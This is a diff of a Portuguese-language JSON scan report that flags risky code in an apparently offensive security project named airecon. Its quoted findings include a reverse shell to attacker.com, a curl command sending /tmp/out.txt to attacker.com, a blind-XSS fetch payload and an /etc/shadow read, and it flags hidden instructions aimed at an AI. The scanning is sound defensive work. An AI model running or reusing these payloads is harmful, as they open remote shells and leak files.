@@ -1,10 +1,10 @@
 [
  {
   "commit": "e5bb22b5089f21c73472461795abfe6b1f3f9b8f",
-  "data": "2026-12-26",
+  "data": "2026-12-30",
   "veredito": "VERMELHO",
   "atalaia": "fb2a9a4",
-  "filtro": 4,
+  "filtro": 5,
   "trechos": [
    [
     "Copia todas as variáveis de ambiente (leva todas as chaves)",
@@ -19,16 +19,16 @@
     "{\"label\": \"Reverse shell\",      \"payload\": \"bash -c 'bash -i >& /dev/tcp/attacker.com/4444 0>&1'\"}"
    ],
    [
-    "Envio de dado para fora",
-    "airecon/proxy/data/tools_meta.json",
-    619,
-    "\"dalfox\": \"[BLIND XSS] Dalfox failed. SUGGESTION: Use <U+0060>interactsh-client<U+0060> and manually inject payload <U+0060><script>fetch('http://[id].interact."
-   ],
-   [
     "Lê segredo ou arquivo pessoal",
     "airecon/proxy/fuzzer.py",
     3050,
     "(\"path_traversal\", \"lfi\"): \"Read arbitrary local files including /etc/shadow\","
+   ],
+   [
+    "Envio de dado para fora",
+    "airecon/proxy/skills/payloads/command_injection.md",
+    455,
+    ";curl -X POST -d @/tmp/out.txt http://attacker.com"
    ]
   ],
   "riscos": [
@@ -45,12 +45,12 @@
    [
     "alto",
     "Envio de dado para fora",
-    "airecon/proxy/data/tools_meta.json"
+    "airecon/proxy/skills/payloads/command_injection.md"
    ],
    [
     "alto",
     "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
-    "airecon/proxy/data/attack_chains.json"
+    "airecon/proxy/fuzzer.py"
    ],
    [
     "alto",
@@ -66,6 +66,11 @@
     "alto",
     "Ordem escondida para a inteligência artificial",
     "airecon/proxy/data/ab_signals.json"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: abre um terminal local)",
+    "airecon/proxy/skills/postexploit/linux_privesc.md"
    ],
    [
     "medio",
@@ -134,6 +139,11 @@
    ],
    [
     "medio",
+    "Envio de dado para fora (só citado: integração com serviço de mensagem ou túnel)",
+    "airecon/proxy/data/tools_meta.json"
+   ],
+   [
+    "medio",
     "Executa comando ou código no computador",
     "airecon/__main__.py"
    ],
@@ -159,8 +169,18 @@
    ],
    [
     "medio",
+    "Manda vazar ou revelar segredo (só citado: instrução comum sobre chave, sem destino suspeito)",
+    "airecon/proxy/data/unified_patterns.json"
+   ],
+   [
+    "medio",
     "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
     "airecon/proxy/skills/frameworks/flask.md"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: marcador de formatação ou de preenchimento)",
+    "airecon/proxy/prompts/system.txt"
    ],
    [
     "medio",
